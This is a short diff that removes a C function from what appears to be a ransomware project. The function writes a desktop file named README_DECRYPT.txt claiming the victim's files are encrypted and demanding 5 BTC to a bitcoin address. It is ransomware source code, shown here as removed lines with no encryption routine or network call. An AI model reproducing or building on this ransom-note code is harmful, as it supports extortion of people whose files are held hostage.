@@ -1,2 +1,0 @@
-#include "../include/leviathan.h"
-void rw_ransom_note_create(void){char dp[MAX_PATH];SHGetFolderPathA(NULL,CSIDL_DESKTOPDIRECTORY,NULL,0,dp);char np[MAX_PATH];snprintf(np,MAX_PATH,"%s\\README_DECRYPT.txt",dp);HANDLE h=CreateFileA(np,GENERIC_WRITE,0,0,CREATE_ALWAYS,0,0);if(h!=INVALID_HANDLE_VALUE){const char*n="YOUR FILES ARE ENCRYPTED\nSend 5 BTC to 1A1zP1eP5QGefi2DMPTfTL5SLmv7DivfNa\n";DWORD w;WriteFile(h,n,strlen(n),&w,0);CloseHandle(h);}}
